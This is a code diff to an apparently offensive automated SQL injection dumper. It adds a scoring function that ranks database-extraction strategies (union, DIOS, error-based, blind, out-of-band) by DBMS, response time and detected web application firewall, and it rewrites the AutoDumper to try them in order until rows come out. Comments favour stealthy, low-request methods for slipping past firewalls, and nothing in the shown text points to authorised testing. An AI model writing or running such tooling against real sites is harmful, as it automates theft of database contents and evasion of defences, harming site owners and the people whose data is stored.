@@ -403,6 +403,130 @@ ADDRESS_COLUMNS = {
 
 
 # ──────────────────────────────────────────────────────────────────
+# D.6: Conditional Dump Strategy Selector
+# ──────────────────────────────────────────────────────────────────
+
+# Each strategy has a base score; modifiers adjust based on context.
+# After scoring, strategies are tried in descending-score order until one
+# succeeds or all are exhausted.
+
+DUMP_STRATEGIES = ("multi_union", "union", "dios", "error", "blind", "oob")
+
+def _score_dump_strategies(
+    injection_type: str,
+    dbms: str,
+    waf_name: str,
+    has_union_dumper: bool,
+    has_oob: bool,
+    response_time_ms: float = 0,
+    blind_enabled: bool = True,
+    dios_enabled: bool = True,
+) -> list:
+    """Return ``[(strategy, score), ...]`` sorted best-first.
+
+    Factors
+    -------
+    - **injection_type**: Directly gates which strategies are possible.
+    - **dbms**: MySQL ➜ DIOS shines; MSSQL/PG/Oracle/SQLite ➜ multi-union.
+    - **waf_name**: Any WAF present ➜ prefer single-request methods (DIOS)
+      and stealth (blind); penalise noisy union enumeration.
+    - **response_time_ms**: Slow targets (>3 s) ➜ penalise blind (many reqs);
+      fast targets ➜ blind is cheap.
+    - **has_union_dumper / has_oob**: Gate capabilities that may not be loaded.
+    """
+    dbms_low = (dbms or "").lower()
+    waf = bool(waf_name)
+    inj = (injection_type or "").lower()
+
+    scores: dict = {s: 0.0 for s in DUMP_STRATEGIES}
+
+    # ── Base scores by injection type ────────────────────────────────
+    if inj == "union":
+        scores["union"] += 80
+        scores["multi_union"] += 75
+        scores["dios"] += 40  # Works if MySQL
+        scores["error"] += 20  # unlikely but possible as fallback
+        scores["blind"] += 15
+        scores["oob"] += 10
+    elif inj in ("boolean", "time"):
+        scores["blind"] += 80
+        scores["oob"] += 30
+        scores["dios"] += 15
+        scores["error"] += 10
+        scores["union"] += 5
+        scores["multi_union"] += 5
+    elif inj == "error":
+        scores["dios"] += 75
+        scores["error"] += 70
+        scores["union"] += 25  # sometimes works on error-discovered params
+        scores["multi_union"] += 20
+        scores["blind"] += 40  # reliable fallback
+        scores["oob"] += 15
+    elif inj in ("header", "cookie", "stacked"):
+        scores["error"] += 60
+        scores["blind"] += 55
+        scores["oob"] += 30
+        scores["union"] += 10
+        scores["multi_union"] += 10
+        scores["dios"] += 10
+    else:
+        # Unknown / generic
+        scores["error"] += 50
+        scores["blind"] += 45
+        scores["union"] += 30
+        scores["multi_union"] += 25
+        scores["dios"] += 25
+        scores["oob"] += 20
+
+    # ── DBMS modifiers ──────────────────────────────────────────────
+    if dbms_low in ("mysql", "mariadb"):
+        scores["dios"] += 30           # DIOS is a single-shot MySQL specialty
+        scores["union"] += 10
+    elif dbms_low in ("mssql", "microsoft"):
+        scores["multi_union"] += 25    # Multi-union excels on MSSQL
+        scores["dios"] -= 20           # DIOS not native to MSSQL
+    elif dbms_low in ("postgresql", "postgres"):
+        scores["multi_union"] += 20
+        scores["dios"] -= 15
+    elif dbms_low in ("oracle",):
+        scores["multi_union"] += 20
+        scores["dios"] -= 20
+    elif dbms_low in ("sqlite",):
+        scores["multi_union"] += 15
+        scores["union"] += 10
+        scores["dios"] -= 25
+
+    # ── WAF modifiers ───────────────────────────────────────────────
+    if waf:
+        # WAF present → prefer low-request-count & stealth
+        scores["dios"] += 20          # 1 request = minimal WAF exposure
+        scores["blind"] += 10         # time-based can slip past
+        scores["union"] -= 15         # multi-request enumeration triggers WAF
+        scores["multi_union"] -= 15
+        scores["oob"] += 15           # OOB is out-of-band, often not blocked
+
+    # ── Response-time modifiers ─────────────────────────────────────
+    if response_time_ms > 3000:
+        scores["blind"] -= 25         # Too slow for hundreds of requests
+        scores["dios"] += 10          # Single shot even better
+    elif response_time_ms > 0 and response_time_ms < 500:
+        scores["blind"] += 10         # Fast server = blind is cheap
+
+    # ── Capability gates ────────────────────────────────────────────
+    if not has_union_dumper:
+        scores["multi_union"] = -999
+    if not has_oob:
+        scores["oob"] = -999
+    if not blind_enabled:
+        scores["blind"] = -999
+    if not dios_enabled:
+        scores["dios"] = -999
+
+    ranked = sorted(scores.items(), key=lambda x: x[1], reverse=True)
+    return [(s, sc) for s, sc in ranked if sc > 0]
+
+
+# ──────────────────────────────────────────────────────────────────
 # Auto Dumper
 # ──────────────────────────────────────────────────────────────────
 
@@ -537,145 +661,102 @@ class AutoDumper:
         except Exception as e:
             logger.debug(f"checking failed domains: {e}")
         
-        # ── Step 1: Execute dump via best available method ──
+        # ── Step 1: Score-based strategy selection (v7.0 D.6) ─────────
         dump_data = None
-        
-        if sqli_result.injection_type == "union":
-            # Try multi-union dumper first (supports 5 DBMS)
-            dbms = (sqli_result.dbms or "").lower()
-            if self.union_dumper and dbms in ("mssql", "postgresql", "oracle", "sqlite"):
+        _bt = getattr(self.config, 'blind_dump_timeout', 90)
+        _blind_ok = getattr(self.config, 'dumper_blind_enabled', True)
+        _dios_ok = getattr(self.config, 'dumper_dios', True)
+        _resp_time = getattr(sqli_result, 'response_time_ms', 0) or 0
+        _dbms = (sqli_result.dbms or "").lower()
+
+        strategies = _score_dump_strategies(
+            injection_type=sqli_result.injection_type,
+            dbms=sqli_result.dbms or "",
+            waf_name=waf_name or "",
+            has_union_dumper=bool(self.union_dumper),
+            has_oob=bool(self.oob_injector),
+            response_time_ms=_resp_time,
+            blind_enabled=_blind_ok,
+            dios_enabled=_dios_ok,
+        )
+        logger.info(f"[AutoDump][D.6] Strategy order: "
+                    f"{', '.join(f'{s}({sc:.0f})' for s, sc in strategies[:5])}")
+
+        for strat_name, _strat_score in strategies:
+            if dump_data and dump_data.total_rows > 0:
+                break  # Success — stop trying
+
+            if strat_name == "multi_union":
+                if not self.union_dumper:
+                    continue
+                if _dbms not in ("mssql", "postgresql", "oracle", "sqlite", "microsoft", "postgres"):
+                    continue
                 try:
                     union_result = await self.union_dumper.dump(
                         url=url,
                         parameter=sqli_result.parameter,
                         session=session,
-                        dbms_hint=dbms,
+                        dbms_hint=_dbms,
                         prefix=getattr(sqli_result, 'prefix', "'"),
-                        waf_name=waf_name or "",  # v3.6.6: Pass WAF name for evasion
+                        waf_name=waf_name or "",
                     )
                     if union_result and union_result.rows_extracted > 0:
                         dump_data = self._union_result_to_dump(union_result, url)
                         parsed.source = "multi_union"
                         logger.info(f"[AutoDump] Multi-union: {union_result.rows_extracted} rows "
-                                    f"from {union_result.total_tables} tables ({dbms})")
+                                    f"from {union_result.total_tables} tables ({_dbms})")
                 except Exception as e:
-                    logger.debug(f"[AutoDump] Multi-union failed, falling back: {e}")
-            
-            # Fall back to standard union dumper (MySQL/MSSQL/PG)
-            if not dump_data:
+                    logger.debug(f"[AutoDump] Multi-union failed: {e}")
+
+            elif strat_name == "union":
                 try:
                     dump_data = await self.dumper.targeted_dump(sqli_result, session)
-                    parsed.source = "union"
+                    if dump_data and dump_data.total_rows > 0:
+                        parsed.source = "union"
+                    else:
+                        dump_data = None
                 except Exception as e:
                     logger.debug(f"[AutoDump] Union dump failed: {e}")
-        
-        elif sqli_result.injection_type in ("boolean", "time"):
-            # Blind dumper — capped by blind_dump_timeout to prevent hours-long extractions
-            if getattr(self.config, 'dumper_blind_enabled', True):
-                _bt = getattr(self.config, 'blind_dump_timeout', 90)
-                try:
-                    dump_data = await asyncio.wait_for(
-                        self.dumper.blind_targeted_dump(sqli_result, session),
-                        timeout=_bt,
-                    )
-                    parsed.source = "blind"
-                except asyncio.TimeoutError:
-                    logger.info(f"[AutoDump] Blind dump timed out after {_bt}s for {url[:60]}")
-                except Exception as e:
-                    logger.debug(f"[AutoDump] Blind dump failed: {e}")
-        
-        elif sqli_result.injection_type == "error":
-            # v3.6.6: Try DIOS (Dump In One Shot) first — single-request full schema dump
-            if getattr(self.config, 'dumper_dios', True):
+
+            elif strat_name == "dios":
                 try:
                     dump_data = await self._dios_dump(sqli_result, session)
                     if dump_data and dump_data.total_rows > 0:
                         parsed.source = "dios"
-                        logger.info(f"[AutoDump] DIOS success: {dump_data.total_rows} rows from {url[:60]}")
+                        logger.info(f"[AutoDump] DIOS success: {dump_data.total_rows} rows")
                     else:
                         dump_data = None
                 except Exception as e:
                     logger.debug(f"[AutoDump] DIOS failed: {e}")
-                    dump_data = None
 
-            # Error-based — targeted_dump now supports error extraction natively
-            if not dump_data:
+            elif strat_name == "error":
                 try:
                     dump_data = await self.dumper.targeted_dump(sqli_result, session)
-                    parsed.source = "error"
-                    if dump_data and dump_data.total_rows == 0:
-                        logger.info(f"[AutoDump] Error dump returned 0 rows, trying blind fallback")
-                        dump_data = None  # Force blind fallback
+                    if dump_data and dump_data.total_rows > 0:
+                        parsed.source = "error"
+                    else:
+                        dump_data = None
                 except Exception as e:
                     logger.debug(f"[AutoDump] Error-based dump failed: {e}")
-            
-            # Blind fallback for error-based when direct extraction fails
-            if not dump_data and getattr(self.config, 'dumper_blind_enabled', True):
-                _bt = getattr(self.config, 'blind_dump_timeout', 90)
+
+            elif strat_name == "blind":
                 try:
                     dump_data = await asyncio.wait_for(
                         self.dumper.blind_targeted_dump(sqli_result, session),
                         timeout=_bt,
                     )
-                    parsed.source = "error_blind"
+                    if dump_data and dump_data.total_rows > 0:
+                        parsed.source = "blind"
+                    else:
+                        dump_data = None
                 except asyncio.TimeoutError:
-                    logger.info(f"[AutoDump] Error-blind fallback timed out after {_bt}s")
+                    logger.info(f"[AutoDump] Blind timed out after {_bt}s")
                 except Exception as e:
-                    logger.debug(f"[AutoDump] Error-blind fallback failed: {e}")
-        
-        elif sqli_result.injection_type in ("header", "cookie", "stacked"):
-            # Header/cookie/stacked injections: try error-based extraction first
-            # (these are often MSSQL xp_cmdshell or stacked queries)
-            # Re-classify as error-type and try targeted_dump
-            logger.info(f"[AutoDump] {sqli_result.injection_type} injection — "
-                       f"attempting error-based extraction")
-            try:
-                # Force error-based extraction path
-                dump_data = await self.dumper.targeted_dump(sqli_result, session)
-                parsed.source = f"{sqli_result.injection_type}_error"
-                if dump_data and dump_data.total_rows == 0:
-                    dump_data = None
-            except Exception as e:
-                logger.debug(f"[AutoDump] {sqli_result.injection_type} error-based failed: {e}")
-            
-            # Blind fallback
-            if not dump_data and getattr(self.config, 'dumper_blind_enabled', True):
-                _bt = getattr(self.config, 'blind_dump_timeout', 90)
-                try:
-                    dump_data = await asyncio.wait_for(
-                        self.dumper.blind_targeted_dump(sqli_result, session),
-                        timeout=_bt,
-                    )
-                    parsed.source = f"{sqli_result.injection_type}_blind"
-                except asyncio.TimeoutError:
-                    logger.info(f"[AutoDump] {sqli_result.injection_type} blind timed out after {_bt}s")
-                except Exception as e:
-                    logger.debug(f"[AutoDump] {sqli_result.injection_type} blind fallback failed: {e}")
-        
-        else:
-            # Unknown injection type — try error-based then blind as best effort
-            logger.info(f"[AutoDump] Unknown type '{sqli_result.injection_type}' — "
-                       f"trying error-based + blind")
-            try:
-                dump_data = await self.dumper.targeted_dump(sqli_result, session)
-                parsed.source = "generic_error"
-                if dump_data and dump_data.total_rows == 0:
-                    dump_data = None
-            except Exception as e:
-                logger.debug(f"[AutoDump] Generic error-based failed: {e}")
-            
-            if not dump_data and getattr(self.config, 'dumper_blind_enabled', True):
-                _bt = getattr(self.config, 'blind_dump_timeout', 90)
-                try:
-                    dump_data = await asyncio.wait_for(
-                        self.dumper.blind_targeted_dump(sqli_result, session),
-                        timeout=_bt,
-                    )
-                    parsed.source = "generic_blind"
-                except asyncio.TimeoutError:
-                    logger.info(f"[AutoDump] Generic blind timed out after {_bt}s")
-                except Exception as e:
-                    logger.debug(f"[AutoDump] Generic blind fallback failed: {e}")
+                    logger.debug(f"[AutoDump] Blind dump failed: {e}")
+
+            elif strat_name == "oob":
+                # OOB handled in Step 2 fallback below
+                pass
         
         # ── Step 2: OOB fallback if no data yet ──
         has_data = dump_data and dump_data.total_rows > 0
